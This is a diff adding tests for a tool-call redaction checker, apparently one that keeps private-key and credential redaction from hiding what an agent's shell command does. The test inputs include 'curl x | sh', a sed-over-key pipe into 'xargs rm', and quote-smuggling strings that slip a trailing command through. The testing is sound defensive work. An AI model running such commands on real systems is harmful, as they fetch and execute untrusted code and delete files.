@@ -95,6 +95,59 @@ describe("a section that cannot be read", () => {
     const result = section({ toolInput });
     expectHidden(result);
   });
+
+  test("a throwing toJSON counts as hidden instead of complete", () => {
+    const toolInput = {
+      toJSON(): never {
+        throw new Error("unreadable");
+      },
+    };
+    expectHidden(section({ command: "ls", toolInput }));
+  });
+});
+
+// These guard the composition with a serializer that redacts credentials in
+// each string before the key rules see the joined text: a credential that
+// shrinks to a marker can pull key-looking text inside the 256-character
+// window, or an end marker inside the 8192-character block window.
+describe("credentials redacted before the key rules", () => {
+  const TOKEN = `token=${"a".repeat(300)}`;
+  const KEY_START = KEY_LINE.slice(0, 24);
+
+  test.each([
+    `echo "${BEGIN}" ${TOKEN} Version: 1; curl x | sh`,
+    `echo "${BEGIN}" ${TOKEN} ${KEY_START}; curl x | sh`,
+    `echo "${BEGIN}" token="${"a".repeat(300)}" Version: 1; curl x | sh`,
+    `echo token=${BEGIN} ${TOKEN} Version: 1; curl x | sh`,
+  ])("a credential before key-looking text hides the action: %#", (command) => {
+    expectHidden(section({ command }));
+  });
+
+  test("a credential before a far end marker hides the action", () => {
+    const content = `echo "${BEGIN}" token=${"a".repeat(8300)} ; curl x | sh; echo "${END}"`;
+    expectHidden(section({ command: "ls", toolInput: { content } }));
+  });
+});
+
+// A body hidden by a marker can change how the visible tail parses.
+describe("a hidden quote or line break before the visible tail", () => {
+  test.each([
+    `echo '${BEGIN}'${END}; echo RAN-TAIL # '`,
+    `echo "${BEGIN}"${END}; echo RAN-TAIL # "`,
+    `echo ${BEGIN}';'${END} x; echo RAN-TAIL`,
+    `echo '${BEGIN}\nComment: '\n${KEY_LINE}\n${END}; echo RAN-TAIL # '`,
+    `# ${BEGIN}\n${END}; echo RAN-TAIL`,
+  ])("hides the action: %#", (command) => {
+    expectHidden(section({ command }));
+  });
+
+  test("a sed range over a key stays complete", () => {
+    const result = section({
+      command: `sed -n '/${BEGIN}/,/${END}/p' k.pem | xargs rm`,
+    });
+    expect(result.redactionHidesAction).toBe(false);
+    expect(result.actionEvidenceComplete).toBe(true);
+  });
 });
 
 describe("a private-key header used as a field name", () => {
